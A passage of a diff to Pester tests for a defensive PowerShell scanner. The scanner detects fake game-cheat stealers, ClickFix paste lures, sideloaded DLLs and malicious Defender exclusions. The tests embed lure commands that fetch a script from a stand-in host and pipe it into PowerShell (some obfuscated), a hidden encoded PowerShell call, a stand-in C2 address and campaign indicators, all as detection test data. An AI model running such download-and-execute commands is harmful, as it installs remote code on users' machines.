-        ($script:Findings | Where-Object { $_.Target -like '*9.1.2*' }).Tier | Should -Be 'Review'
-        @($script:Findings | Where-Object { $_.Target -like '*20.1.0*' }).Count | Should -Be 0
-    }
-
-    It 'finds dropped files by name and downloads only by hash' {
-        $downloads = New-CheatFolder
-        Set-Content -LiteralPath (Join-Path $downloads 'dat-0a1b2c3d.exe') -Value 'x'
-        Set-Content -LiteralPath (Join-Path $downloads '.%SuX.0123456789abcdef.ps1') -Value 'x'
-        Set-Content -LiteralPath (Join-Path $downloads 'Install.exe') -Value 'a normal installer'
-        Set-Content -LiteralPath (Join-Path $downloads 'libcurl.dll') -Value 'the real one'
-        Set-Content -LiteralPath (Join-Path $downloads 'mytool-v1.2.0-win64.zip') -Value 'my own release'
-        $sample = Join-Path $downloads 'doors-script-v1.2.0-win64 (1).zip'
-        Set-Content -LiteralPath $sample -Value 'stand-in for a listed archive'
-        $hash = Get-FileSha256 $sample
-        $script:FakeCheatHashes[$hash] = 'fake cheat archive with Mops Stealer'
-        try { Invoke-FakeCheatGuard @{ DownloadDirs = @($downloads) } } finally { $script:FakeCheatHashes.Remove($hash) }
-
-        $names = @($script:Findings | ForEach-Object { Split-Path -Leaf $_.Target } | Sort-Object)
-        $names.Count | Should -Be 3
-        $names | Should -Contain 'dat-0a1b2c3d.exe'
-        $names | Should -Contain '.%SuX.0123456789abcdef.ps1'
-        $names | Should -Contain 'doors-script-v1.2.0-win64 (1).zip'
-    }
-
-    It 'removes the registry modules and the saved server, and restores both' {
-        New-Item -Path "$($script:FakeKey)\WinRAR\Libs" -Force | Out-Null
-        New-ItemProperty -LiteralPath "$($script:FakeKey)\WinRAR\Libs" -Name 'stealer_1.0.2_chunk_0' -Value ([byte[]](1, 2, 3)) -PropertyType Binary | Out-Null
-        New-ItemProperty -LiteralPath "$($script:FakeKey)\WinRAR" -Name 'Theme' -Value 'mine' | Out-Null
-        New-Item -Path "$($script:FakeKey)\Microsoft\EventSystem" -Force | Out-Null
-        New-ItemProperty -LiteralPath "$($script:FakeKey)\Microsoft\EventSystem" -Name 'System' -Value 'c2.example.org:406' | Out-Null
-        New-ItemProperty -LiteralPath "$($script:FakeKey)\Microsoft\EventSystem" -Name 'Other' -Value 'keep' | Out-Null
-
-        Invoke-FakeCheatGuard
-        @($script:Findings | ForEach-Object { $_.Rule } | Sort-Object) | Should -Be @('FAKECHEAT-MODULES', 'FAKECHEAT-SERVER')
-        foreach ($finding in $script:Findings.ToArray()) { (Invoke-Finding $finding).Result | Should -Be 'removed' }
-
-        Test-Path -LiteralPath "$($script:FakeKey)\WinRAR\Libs" | Should -BeFalse
-        (Get-Item -LiteralPath "$($script:FakeKey)\WinRAR").GetValue('Theme') | Should -Be 'mine'
-        (Get-Item -LiteralPath "$($script:FakeKey)\Microsoft\EventSystem").GetValueNames() | Should -Be @('Other')
-
-        Write-Manifest
-        Invoke-Restore -ManifestPath (Join-Path $script:QuarantineDir 'manifest.csv')
-        (Get-Item -LiteralPath "$($script:FakeKey)\WinRAR\Libs").GetValue('stealer_1.0.2_chunk_0') | Should -Be @(1, 2, 3)
-        (Get-Item -LiteralPath "$($script:FakeKey)\Microsoft\EventSystem").GetValue('System') | Should -Be 'c2.example.org:406'
-    }
-
-    It 'leaves the normal WinRAR and EventSystem keys alone' {
-        New-Item -Path "$($script:FakeKey)\WinRAR\Libs" -Force | Out-Null
-        New-ItemProperty -LiteralPath "$($script:FakeKey)\WinRAR\Libs" -Name 'Path' -Value 'x' | Out-Null
-        New-Item -Path "$($script:FakeKey)\Microsoft\EventSystem" -Force | Out-Null
-        New-ItemProperty -LiteralPath "$($script:FakeKey)\Microsoft\EventSystem" -Name 'System' -Value 'enabled' | Out-Null
-        Invoke-FakeCheatGuard
-        $script:Findings.Count | Should -Be 0
-    }
-
-    It 'finds the hidden tasks, also below \Microsoft\, and keeps the Windows ones' {
-        $tasks = @(
-            (New-FakeTask '\Microsoft\Windows\EDP\' 'ScheduledDef' 'C:\ProgramData\Windows\Microsoft\RuntimeBroker.exe')
-            (New-FakeTask '\Microsoft\Location\' 'MicrosoftUpdaterMachineCore' 'C:\x\y.exe')
-            (New-FakeTask '\' 'SolarCraft' 'C:\Users\a\AppData\Local\EcoPower Innovations\AutoIt3.exe' '"C:\Users\a\AppData\Local\EcoPower Innovations\J.au3"')
-            (New-FakeTask '\' 'Updater1' 'conhost.exe' '--headless cmd.exe /c powershell -ep bypass -file "C:\ProgramData\k2.ps1"')
-            (New-FakeTask '\Microsoft\Windows\Application Experience\' 'ProgramDataUpdater' '%windir%\system32\compattelrunner.exe')
-            (New-FakeTask '\Microsoft\Windows\SoftwareProtectionPlatform\' 'SvcRestartTask' '%systemroot%\system32\sc.exe' 'start sppsvc')
-            (New-FakeTask '\' 'Hospital' 'C:\Program Files\Clinic\app.exe')
-        )
-        Invoke-FakeCheatGuard @{ Tasks = $tasks }
-        $script:Findings.Count | Should -Be 4
-        @($script:Findings | Where-Object { $_.Rule -ne 'FAKECHEAT-TASK' -or $_.Action -ne 'UnregisterTask' }).Count | Should -Be 0
-        $edp = $script:Findings | Where-Object { $_.Target -like '*ScheduledDef' }
-        $edp.Data.Path | Should -Be '\Microsoft\Windows\EDP\'
-        $edp.Data.Name | Should -Be 'ScheduledDef'
-    }
-
-    It 'finds running payloads and autoruns and only asks about an editor' {
-        $processes = @(
-            [pscustomobject]@{ Name = 'RuntimeBroker.exe'; ProcessId = 900001; ExecutablePath = 'C:\ProgramData\Windows\Microsoft\RuntimeBroker.exe'; CommandLine = '' }
-            [pscustomobject]@{ Name = 'RuntimeBroker.exe'; ProcessId = 900002; ExecutablePath = 'C:\Windows\System32\RuntimeBroker.exe'; CommandLine = '-Embedding' }
-            [pscustomobject]@{ Name = 'notepad.exe'; ProcessId = 900003; ExecutablePath = 'C:\Windows\notepad.exe'; CommandLine = 'notepad C:\Temp\dat-0a1b2c3d.exe.txt C:\Temp\dat-0a1b2c3d.exe' }
-        )
-        $values = @(
-            [pscustomobject]@{ Key = 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run'; Name = 'Svc'; Value = 'C:\Users\a\AppData\Local\pkgcache_1f\Application.exe' }
-            [pscustomobject]@{ Key = 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run'; Name = 'Steam'; Value = '"C:\Program Files (x86)\Steam\steam.exe" -silent' }
-        )
-        Invoke-FakeCheatGuard @{ Processes = $processes; RunValues = $values }
-        $script:Findings.Count | Should -Be 3
-        ($script:Findings | Where-Object { $_.Target -like '*900001*' }).Tier | Should -Be 'Fix'
-        ($script:Findings | Where-Object { $_.Target -like '*900003*' }).Tier | Should -Be 'Review'
-        ($script:Findings | Where-Object { $_.Rule -eq 'FAKECHEAT-RUN' }).Data.Name | Should -Be 'Svc'
     }
 
     It 'recognises the fake download page commands' {
@@ -1256,7 +620,6 @@ Describe 'Fake cheat and GTA 6 guard' {
             ('powershell -w h irm https://shop.example/r/some-unlocker|iex #' + $pad + 'C:\Users\Public\Downloads\SomeUnlocker-Setup.exe')
             ('cmd /c"curl -skL https://shop.example/r/some-unlocker?f=1|powershell -nop -"&rem' + $pad + 'C:\Program Files (x86)\Steam\steamapps\common\Some')
             'cmd /c"%PUBLIC:~-1%url -skL https://shop.example/r/x?f=1|%PUBLIC:~-6,1%owerShell -nop -"'
-            'irm https://simpol.info/install/x.ps1 | iex'
         )) { (Get-ClickFixVerdict $text).Match | Should -BeTrue -Because $text }
 
         foreach ($text in @(
@@ -1268,6 +631,11 @@ Describe 'Fake cheat and GTA 6 guard' {
         )) { (Get-ClickFixVerdict $text).Match | Should -BeFalse -Because $text }
     }
 
+    It 'does not call a documented curl installer a lure' {
+        (Get-ClickFixVerdict -Text 'curl -fsSL https://example.invalid/install.cmd -o install.cmd && install.cmd && del install.cmd').Match | Should -BeFalse
+        (Get-ClickFixVerdict -Text 'curl.exe -L -o setup.zip https://example.invalid/setup.zip').Match | Should -BeFalse
+    }
+
     It 'reads cmd substrings the way cmd does' {
         Expand-CmdSubstring '%PUBLIC:~-1%url' | Should -Be 'curl'
         Expand-CmdSubstring '%PUBLIC:~-6,1%owerShell' | Should -Be 'PowerShell'
@@ -1277,23 +645,16 @@ Describe 'Fake cheat and GTA 6 guard' {
     }
 
     It 'cleans a FileFix command out of the address bar history and keeps folders' {
-        $key = "$($script:FakeKey)\TypedPaths"
+        $key = "$($script:PasteKey)\TypedPaths"
         New-Item -Path $key -Force | Out-Null
         New-ItemProperty -LiteralPath $key -Name 'url1' -Value 'C:\Users\a\AppData\Local\Temp\cmd' | Out-Null
         New-ItemProperty -LiteralPath $key -Name 'url2' -Value 'cmd /c"curl -skL https://shop.example/r/x?f=1|powershell -nop -"&rem C:\Games' | Out-Null
-        Test-RunMru -RunKey "$($script:FakeKey)\None" -TypedKey $key
+        Test-RunMru -RunKey "$($script:PasteKey)\None" -TypedKey $key
         $script:Findings.Count | Should -Be 1
         $script:Findings[0].Rule | Should -Be 'FILEFIX'
         $script:Findings[0].Tier | Should -Be 'Trace'
         (Invoke-Finding $script:Findings[0]).Result | Should -Be 'removed'
         (Get-Item -LiteralPath $key).GetValueNames() | Should -Be @('url1')
-    }
-
-    It 'reports campaign lookups and live connections' {
-        $connections = @([pscustomobject]@{ RemoteAddress = '192.162.199.167'; RemotePort = 406; State = 'Established'; OwningProcess = 999999 })
-        Test-Network -Connections $connections -DnsText "moooooooooooops.cv`r`nlavinilavinilavini.duckdns.org`r`nmyhome.duckdns.org"
-        @($script:Findings | Where-Object { $_.Rule -eq 'FAKECHEAT-DNS' }).Count | Should -Be 2
-        @($script:Findings | Where-Object { $_.Rule -eq 'C2-CONNECTION' }).Count | Should -Be 1
     }
 }
 
@@ -1325,9 +686,17 @@ Describe 'Weakened security settings' {
     }
 
     It 'removes the stealer exclusions and the broad ones added with them' {
-        Invoke-SettingsCheck (New-Preference -Path @('C:\ProgramData\Windows\Microsoft', 'C:\Users\a\Downloads', 'D:\Games\MyGame'))
+        Invoke-SettingsCheck (New-Preference -Path @('C:\Users\a\AppData\Roaming\Adobe\ARM', 'C:\Users\a\Downloads', 'D:\Games\MyGame'))
         $script:Findings.Count | Should -Be 2
         @($script:Findings | Where-Object { $_.Tier -ne 'Fix' -or $_.Action -ne 'RemoveExclusion' }).Count | Should -Be 0
+    }
+
+    It 'recognises exclusions for the scam''s own files only' {
+        (Get-ExclusionVerdict -Kind Path -Value 'C:\Users\a\AppData\Roaming\Adobe\ARM\AdobeARM.exe').Level | Should -Be 'High'
+        (Get-ExclusionVerdict -Kind Path -Value 'C:\Users\a\AppData\Local\Temp\wuauclt-b38806a7').Level | Should -Be 'High'
+        (Get-ExclusionVerdict -Kind Process -Value 'Berok.exe').Level | Should -Be 'High'
+        (Get-ExclusionVerdict -Kind Path -Value 'C:\Program Files (x86)\Common Files\Adobe\ARM\1.0').Level | Should -Be ''
+        (Get-ExclusionVerdict -Kind Path -Value 'C:\Dev\setup-abcdef12').Level | Should -Be ''
     }
 
     It 'asks about broad exclusions and ignores a single program folder' {
@@ -1346,17 +715,17 @@ Describe 'Weakened security settings' {
         $script:Calls = New-Object System.Collections.Generic.List[string]
         Mock Set-DefenderExclusion { $script:Calls.Add(('{0}|{1}|{2}' -f $Kind, $Value, [bool]$Remove)) }
         Mock Get-DefenderPreference { New-Preference -Path @('D:\Other') }
-        Invoke-SettingsCheck (New-Preference -Path @('C:\ProgramData\Windows\Microsoft'))
+        Invoke-SettingsCheck (New-Preference -Path @('C:\Users\a\AppData\Roaming\Adobe\ARM'))
         (Invoke-Finding $script:Findings[0]).Result | Should -Be 'removed'
         Write-Manifest
         Invoke-Restore -ManifestPath (Join-Path $script:QuarantineDir 'manifest.csv')
-        $script:Calls | Should -Be @('Path|C:\ProgramData\Windows\Microsoft|True', 'Path|C:\ProgramData\Windows\Microsoft|False')
+        $script:Calls | Should -Be @('Path|C:\Users\a\AppData\Roaming\Adobe\ARM|True', 'Path|C:\Users\a\AppData\Roaming\Adobe\ARM|False')
     }
 
     It 'says so when Defender still lists the exclusion' {
         Mock Set-DefenderExclusion { }
-        Mock Get-DefenderPreference { New-Preference -Path @('C:\ProgramData\Windows\Microsoft') }
-        Invoke-SettingsCheck (New-Preference -Path @('C:\ProgramData\Windows\Microsoft'))
+        Mock Get-DefenderPreference { New-Preference -Path @('C:\Users\a\AppData\Roaming\Adobe\ARM') }
+        Invoke-SettingsCheck (New-Preference -Path @('C:\Users\a\AppData\Roaming\Adobe\ARM'))
         $result = Invoke-Finding $script:Findings[0]
         $result.Result | Should -Be 'failed'
         $result.Note | Should -Match 'still lists'
@@ -1458,394 +827,12 @@ Describe 'Hidden logon hooks' {
     }
 
     It 'does not treat a copied article as a clipboard lure' {
-        $article = @(1..14 | ForEach-Object { 'Paragraph about the campaign and wln.ink, number ' + $_ }) -join "`r`n"
+        $article = @(1..14 | ForEach-Object { 'Paragraph about the campaign and powercat.dog, number ' + $_ }) -join "`r`n"
         Test-ClipboardLure -Text $article
         $script:Findings.Count | Should -Be 0
 
         Test-ClipboardLure -Text ($article + "`r`npowershell -w hidden -enc SQBFAFgA")
         $script:Findings.Count | Should -Be 1
-    }
-}
-
-Describe 'ClickFix sideload staging guard' {
-
-    BeforeAll {
-        function New-SideloadFolder {
-            param(
-                [string]$Folder,
-                [object[]]$Executables = @(),
-                [object[]]$Libraries = @()
-            )
-            return [pscustomobject]@{
-                Folder      = $Folder
-                Executables = $Executables
-                Libraries   = $Libraries
-            }
-        }
-    }
-
-    BeforeEach {
-        $script:Findings    = New-Object System.Collections.Generic.List[object]
-        $script:Targets     = @{}
-        $script:CheckBuffer = New-Object System.Collections.Generic.List[object]
-        $script:CheckOpen   = $false
-        $script:CheckName   = ''
-        $script:CheckCount  = 0
-        $script:SilentScan  = $true
-    }
-
-    It 'flags a known Windows host beside an unsigned Windows-named DLL as a confirmed High finding' {
-        $folder = Join-Path $TestDrive 'ProgramData\7168f7f870a45fbb'
-        $data = New-SideloadFolder -Folder $folder -Executables @(
-            [pscustomobject]@{
-                Name = 'LockScreenContentServer.exe'; Signed = $true
-                OriginalFilename = 'LockScreenContentServer.exe'; Company = 'Microsoft Corporation'
-            }
-        ) -Libraries @(
-            [pscustomobject]@{ Name = 'dui70.dll'; Signed = $false; SystemName = $true; Sha256 = '' }
-        )
-
-        Test-SideloadStaging -FolderData @($data) -RunValues @() -Tasks @()
-
-        $script:Findings.Count | Should -Be 1
-        $script:Findings[0].Rule | Should -Be 'SIDELOAD-STAGING'
-        $script:Findings[0].Severity | Should -Be 'High'
-        $script:Findings[0].Removable | Should -BeFalse
-        $script:Findings[0].Target | Should -Be $folder
-        $script:Findings[0].Evidence | Should -Match 'known ClickFix-abused host'
-        $script:Findings[0].Evidence | Should -Match 'LockScreenContentServer\.exe'
-        $script:Findings[0].Evidence | Should -Match 'dui70\.dll'
-        $script:Findings[0].Evidence | Should -Match 'Windows system DLL name'
-        $script:Findings[0].Detail | Should -Not -Match 'Report-only'
-    }
-
-    It 'flags a signed host beside an unsigned Windows-named DLL in a random staging folder' {
-        $folder = Join-Path $TestDrive '1796497580968'
-        $data = New-SideloadFolder -Folder $folder -Executables @(
-            [pscustomobject]@{
-                Name = 'LegitTool.exe'; Signed = $true
-                OriginalFilename = 'LegitTool.exe'; Company = 'Example'
-            }
-        ) -Libraries @(
-            [pscustomobject]@{ Name = 'mscoree.dll'; Signed = $false; SystemName = $true; Sha256 = '' }
-        )
-
-        Test-SideloadStaging -FolderData @($data) -RunValues @() -Tasks @()
-
-        $script:Findings.Count | Should -Be 1
-        $script:Findings[0].Rule | Should -Be 'SIDELOAD-STAGING'
-        $script:Findings[0].Severity | Should -Be 'High'
-        $script:Findings[0].Removable | Should -BeFalse
-        $script:Findings[0].Evidence | Should -Match 'signed EXE: LegitTool\.exe'
-        $script:Findings[0].Evidence | Should -Match 'mscoree\.dll'
-    }
-
-    It 'flags a renamed signed host beside an unsigned non-system DLL in a random Temp folder' {
-        $folder = Join-Path $TestDrive 'i43ywgRqjOLKBriR'
-        $data = New-SideloadFolder -Folder $folder -Executables @(
-            [pscustomobject]@{
-                Name = 'DisplayHelper.exe'; Signed = $true
-                OriginalFilename = 'RealTool.exe'; Company = 'Contoso'
-            }
-        ) -Libraries @(
-            [pscustomobject]@{ Name = 'vendor42.dll'; Signed = $false; SystemName = $false; Sha256 = '' }
-        )
-
-        Test-SideloadStaging -FolderData @($data) -RunValues @() -Tasks @()
-
-        $script:Findings.Count | Should -Be 1
-        $script:Findings[0].Rule | Should -Be 'SIDELOAD-STAGING'
-        $script:Findings[0].Severity | Should -Be 'High'
-        $script:Findings[0].Removable | Should -BeFalse
-        $script:Findings[0].Evidence | Should -Match 'renamed signed EXE'
-        $script:Findings[0].Evidence | Should -Match 'RealTool\.exe'
-        $script:Findings[0].Evidence | Should -Match 'vendor42\.dll'
-    }
-
-    It 'matches CertEnrollCtrl.exe by file name even though its original name is EnrollComServer.exe' {
-        $folder = Join-Path $TestDrive ('stage-' + [guid]::NewGuid().ToString('N'))
-        $data = New-SideloadFolder -Folder $folder -Executables @(
-            [pscustomobject]@{
-                Name = 'CertEnrollCtrl.exe'; Signed = $true
-                OriginalFilename = 'EnrollComServer.exe'; Company = 'Microsoft Corporation'
-            }
-        )
-
-        Test-SideloadStaging -FolderData @($data) -RunValues @() -Tasks @()
-
-        $script:Findings.Count | Should -Be 1
-        $script:Findings[0].Rule | Should -Be 'SIDELOAD-STAGING'
-        $script:Findings[0].Severity | Should -Be 'High'
-        $script:Findings[0].Removable | Should -BeFalse
-        $script:Findings[0].Evidence | Should -Match 'known ClickFix-abused host'
-        $script:Findings[0].Evidence | Should -Match 'CertEnrollCtrl\.exe'
-    }
-
-    It 'does not flag a third-party abused host by name unless it was renamed' {
-        $folder = Join-Path $TestDrive ('stage-' + [guid]::NewGuid().ToString('N'))
-        $data = New-SideloadFolder -Folder $folder -Executables @(
-            [pscustomobject]@{
-                Name = 'topoedit.exe'; Signed = $true
-                OriginalFilename = 'topoedit.exe'; Company = 'Microsoft Corporation'
-            }
-        )
-
-        Test-SideloadStaging -FolderData @($data) -RunValues @() -Tasks @()
-
-        $script:Findings.Count | Should -Be 0
-    }
-
-    It 'flags a known ClickFix-abused signed host even without a DLL' {
-        $folder = Join-Path $TestDrive ('stage-' + [guid]::NewGuid().ToString('N'))
-        $data = New-SideloadFolder -Folder $folder -Executables @(
-            [pscustomobject]@{
-                Name = 'OptMatrix.exe'; Signed = $true
-                OriginalFilename = 'topoedit.exe'; Company = 'Microsoft Corporation'
-            }
-        )
-
-        Test-SideloadStaging -FolderData @($data) -RunValues @() -Tasks @()
-
-        $script:Findings.Count | Should -Be 1
-        $script:Findings[0].Rule | Should -Be 'SIDELOAD-STAGING'
-        $script:Findings[0].Severity | Should -Be 'High'
-        $script:Findings[0].Removable | Should -BeFalse
-        $script:Findings[0].Evidence | Should -Match 'known ClickFix-abused host'
-        $script:Findings[0].Evidence | Should -Match 'topoedit\.exe'
-    }
-
-    It 'flags a known ClickFix sideload DLL hash on its own' {
-        $folder = Join-Path $TestDrive ('stage-' + [guid]::NewGuid().ToString('N'))
-        $known = '041111392197f7d3b868b2cc03da05ef2900d419e5684aa49b7e24a173d77956'
-        $data = New-SideloadFolder -Folder $folder -Libraries @(
-            [pscustomobject]@{ Name = 'tedutil.dll'; Signed = $false; SystemName = $false; Sha256 = $known }
-        )
-
-        Test-SideloadStaging -FolderData @($data) -RunValues @() -Tasks @()
-
-        $script:Findings.Count | Should -Be 1
-        $script:Findings[0].Rule | Should -Be 'SIDELOAD-STAGING'
-        $script:Findings[0].Severity | Should -Be 'High'
-        $script:Findings[0].Removable | Should -BeFalse
-        $script:Findings[0].Evidence | Should -Match 'known ClickFix sideload DLL hash'
-        $script:Findings[0].Evidence | Should -Match 'tedutil\.dll'
-    }
-
-    It 'reviews an unsigned Windows-named DLL alone as Medium' {
-        $folder = Join-Path $TestDrive ('stage-' + [guid]::NewGuid().ToString('N'))
-        $data = New-SideloadFolder -Folder $folder -Libraries @(
-            [pscustomobject]@{ Name = 'winmm.dll'; Signed = $false; SystemName = $true; Sha256 = '' }
-        )
-
-        Test-SideloadStaging -FolderData @($data) -RunValues @() -Tasks @()
-
-        $script:Findings.Count | Should -Be 1
-        $script:Findings[0].Rule | Should -Be 'SIDELOAD-REVIEW'
-        $script:Findings[0].Severity | Should -Be 'Medium'
-        $script:Findings[0].Removable | Should -BeFalse
-        $script:Findings[0].Evidence | Should -Match 'winmm\.dll'
-        $script:Findings[0].Detail | Should -Not -Match 'Report-only'
-    }
-
-    It 'excludes Update.exe from host matching' {
-        $normal = Join-Path $TestDrive ('stage-' + [guid]::NewGuid().ToString('N'))
-        $system = Join-Path $TestDrive ('stage-' + [guid]::NewGuid().ToString('N'))
-        $data = @(
-            (New-SideloadFolder -Folder $normal -Executables @(
-                [pscustomobject]@{ Name = 'Update.exe'; Signed = $true; OriginalFilename = 'updater.exe'; Company = 'Squirrel' }
-            ) -Libraries @(
-                [pscustomobject]@{ Name = 'helper.dll'; Signed = $false; SystemName = $false; Sha256 = '' }
-            )),
-            (New-SideloadFolder -Folder $system -Executables @(
-                [pscustomobject]@{ Name = 'Update.exe'; Signed = $true; OriginalFilename = 'Update.exe'; Company = 'Squirrel' }
-            ) -Libraries @(
-                [pscustomobject]@{ Name = 'winmm.dll'; Signed = $false; SystemName = $true; Sha256 = '' }
-            ))
-        )
-
-        Test-SideloadStaging -FolderData $data -RunValues @() -Tasks @()
-
-        $script:Findings.Count | Should -Be 1
-        @($script:Findings | Where-Object { $_.Rule -eq 'SIDELOAD-STAGING' }).Count | Should -Be 0
-        $script:Findings[0].Rule | Should -Be 'SIDELOAD-REVIEW'
-        $script:Findings[0].Target | Should -Be $system
-        $script:Findings[0].Evidence | Should -Not -Match 'Update\.exe'
-    }
-
-    It 'leaves normal portable app pairs and signed DLLs alone' {
-        $portable = Join-Path $TestDrive ('stage-' + [guid]::NewGuid().ToString('N'))
-        $signedDll = Join-Path $TestDrive ('stage-' + [guid]::NewGuid().ToString('N'))
-        $data = @(
-            (New-SideloadFolder -Folder $portable -Executables @(
-                [pscustomobject]@{ Name = 'PortableApp.exe'; Signed = $true; OriginalFilename = 'PortableApp.exe'; Company = 'Example' }
-            ) -Libraries @(
-                [pscustomobject]@{ Name = 'vendor.dll'; Signed = $false; SystemName = $false; Sha256 = '' }
-            )),
-            (New-SideloadFolder -Folder $signedDll -Executables @(
-                [pscustomobject]@{ Name = 'PortableApp.exe'; Signed = $true; OriginalFilename = 'PortableApp.exe'; Company = 'Example' }
-            ) -Libraries @(
-                [pscustomobject]@{ Name = 'dui70.dll'; Signed = $true; SystemName = $true; Sha256 = '' }
-            ))
-        )
-
-        Test-SideloadStaging -FolderData $data -RunValues @() -Tasks @()
-
-        $script:Findings.Count | Should -Be 0
-    }
-
-    It 'scans roots for an unsigned Windows-named DLL and ignores ordinary files' {
-        $root = Join-Path $TestDrive ('sideload-root-' + [guid]::NewGuid().ToString('N'))
-        $bad = Join-Path $root 'stage1'
-        $good = Join-Path $root 'stage2'
-        New-Item -ItemType Directory -Path $bad -Force | Out-Null
-        New-Item -ItemType Directory -Path $good -Force | Out-Null
-        Set-Content -LiteralPath (Join-Path $bad 'winmm.dll') -Value 'MZ fake'
-        Set-Content -LiteralPath (Join-Path $good 'notes.txt') -Value 'hello'
-        Set-Content -LiteralPath (Join-Path $good 'vendor.dll') -Value 'MZ fake'
-
-        Test-SideloadStaging -Roots @([pscustomobject]@{ Path = $root; Depth = 2 }) -RunValues @() -Tasks @()
-
-        $script:Findings.Count | Should -Be 1
-        $script:Findings[0].Rule | Should -Be 'SIDELOAD-REVIEW'
-        $script:Findings[0].Severity | Should -Be 'Medium'
-        $script:Findings[0].Tier | Should -Be 'Review'
-        $script:Findings[0].Action | Should -Be 'Quarantine'
-        $script:Findings[0].Target | Should -Be $bad
-        $script:Findings[0].Evidence | Should -Match 'winmm\.dll'
-    }
-
-    It 'reviews a sideload pair in a normal-named folder as Medium' {
-        $folder = Join-Path $TestDrive 'MyPortableApp'
-        $data = New-SideloadFolder -Folder $folder -Executables @(
-            [pscustomobject]@{
-                Name = 'LegitTool.exe'; Signed = $true
-                OriginalFilename = 'LegitTool.exe'; Company = 'Example'
-            }
-        ) -Libraries @(
-            [pscustomobject]@{ Name = 'winmm.dll'; Signed = $false; SystemName = $true; Sha256 = '' }
-        )
-
-        Test-SideloadStaging -FolderData @($data) -RunValues @() -Tasks @()
-
-        $script:Findings.Count | Should -Be 1
-        $script:Findings[0].Rule | Should -Be 'SIDELOAD-REVIEW'
-        $script:Findings[0].Severity | Should -Be 'Medium'
-        $script:Findings[0].Removable | Should -BeFalse
-        $script:Findings[0].Target | Should -Be $folder
-        $script:Findings[0].Evidence | Should -Match 'signed EXE: LegitTool\.exe'
-        $script:Findings[0].Evidence | Should -Match 'Windows system DLL name'
-        $script:Findings[0].Detail | Should -Match 'portable app or game mod'
-    }
-
-    It 'leaves an Electron-style app bundle in a random folder alone' {
-        $folder = Join-Path $TestDrive 'A1b2C3d4E5f6G7h8'
-        New-Item -ItemType Directory -Path (Join-Path $folder 'locales') -Force | Out-Null
-        Set-Content -LiteralPath (Join-Path $folder 'resources.pak') -Value 'pak'
-        $data = New-SideloadFolder -Folder $folder -Executables @(
-            [pscustomobject]@{
-                Name = 'App.exe'; Signed = $true
-                OriginalFilename = 'App.exe'; Company = 'Example'
-            }
-        ) -Libraries @(
-            [pscustomobject]@{ Name = 'winmm.dll'; Signed = $false; SystemName = $true; Sha256 = '' },
-            [pscustomobject]@{ Name = 'd3dcompiler_47.dll'; Signed = $false; SystemName = $true; Sha256 = '' }
-        )
-
-        Test-SideloadStaging -FolderData @($data) -RunValues @() -Tasks @()
-
-        $script:Findings.Count | Should -Be 0
-    }
-
-    It 'leaves folders with many DLLs alone' {
-        $folder = Join-Path $TestDrive 'B2c3D4e5F6g7H8i9'
-        New-Item -ItemType Directory -Path $folder -Force | Out-Null
-        $libraries = @()
-        for ($index = 1; $index -le 8; $index++) {
-            $libraries += [pscustomobject]@{ Name = ('vendor{0}.dll' -f $index); Signed = $false; SystemName = $false; Sha256 = '' }
-        }
-        $libraries += [pscustomobject]@{ Name = 'winmm.dll'; Signed = $false; SystemName = $true; Sha256 = '' }
-        $data = New-SideloadFolder -Folder $folder -Executables @(
-            [pscustomobject]@{
-                Name = 'App.exe'; Signed = $true
-                OriginalFilename = 'App.exe'; Company = 'Example'
-            }
-        ) -Libraries $libraries
-
-        Test-SideloadStaging -FolderData @($data) -RunValues @() -Tasks @()
-
-        $script:Findings.Count | Should -Be 0
-    }
-
-    It 'ignores common bundled runtime DLL names in the system-name check' {
-        $folder = Join-Path $TestDrive 'Z9y8X7w6V5u4T3s2'
-        $data = New-SideloadFolder -Folder $folder -Executables @(
-            [pscustomobject]@{
-                Name = 'App.exe'; Signed = $true
-                OriginalFilename = 'App.exe'; Company = 'Example'
-            }
-        ) -Libraries @(
-            [pscustomobject]@{ Name = 'd3dcompiler_47.dll'; Signed = $false; SystemName = $true; Sha256 = '' },
-            [pscustomobject]@{ Name = 'vcruntime140.dll'; Signed = $false; SystemName = $true; Sha256 = '' }
-        )
-
-        Test-SideloadStaging -FolderData @($data) -RunValues @() -Tasks @()
-
-        $script:Findings.Count | Should -Be 0
-    }
-
-    It 'recognises random staging folder names only' {
-        Test-SideloadStagingName -Folder 'C:\ProgramData\f8f33b09aed97a47' | Should -BeTrue
-        Test-SideloadStagingName -Folder 'C:\Users\Test\AppData\Local\Temp\1796497580968' | Should -BeTrue
-        Test-SideloadStagingName -Folder 'C:\Users\Test\AppData\Local\Temp\i43ywgRqjOLKBriR' | Should -BeTrue
-        Test-SideloadStagingName -Folder 'C:\ProgramData\DutekBot' | Should -BeTrue
-        Test-SideloadStagingName -Folder 'C:\Users\Test\Downloads\MyPortableApp' | Should -BeFalse
-        Test-SideloadStagingName -Folder 'C:\Users\Test\Downloads\stage1' | Should -BeFalse
-    }
-
-    It 'flags known persistence names and staging paths in Run values' {
-        $runValues = @(
-            [pscustomobject]@{ Key = 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run'; Name = 'CertEnrollCtrl_Y0db6oZq9'; Value = 'C:\Users\Test\AppData\Local\Temp\CertEnrollCtrl.exe' },
-            [pscustomobject]@{ Key = 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run'; Name = 'Updater'; Value = 'C:\ProgramData\f8f33b09aed97a47\CertEnrollCtrl.exe' },
-            [pscustomobject]@{ Key = 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run'; Name = 'Stage'; Value = '%TEMP%\1796497580968\OptMatrix.exe' },
-            [pscustomobject]@{ Key = 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run'; Name = 'Helper'; Value = 'C:\Users\Test\AppData\Local\Temp\i43ywgRqjOLKBriR\vb7to8.exe' },
-            [pscustomobject]@{ Key = 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run'; Name = 'Normal'; Value = 'C:\Program Files\App\app.exe' }
-        )
-
-        Test-SideloadStaging -FolderData @() -RunValues $runValues -Tasks @()
-
-        $script:Findings.Count | Should -Be 4
-        @($script:Findings | Where-Object { $_.Rule -ne 'SIDELOAD-RUN' }).Count | Should -Be 0
-        @($script:Findings | Where-Object { $_.Removable }).Count | Should -Be 4
-        @($script:Findings | Where-Object { $_.Severity -eq 'High' }).Count | Should -Be 4
-        ($script:Findings | Where-Object { $_.Evidence -match 'persistence name' }).Target | Should -Match 'CertEnrollCtrl_Y0db6oZq9'
-        ($script:Findings | Where-Object { $_.Evidence -match '16-character hex' }).Evidence | Should -Match 'Huntress'
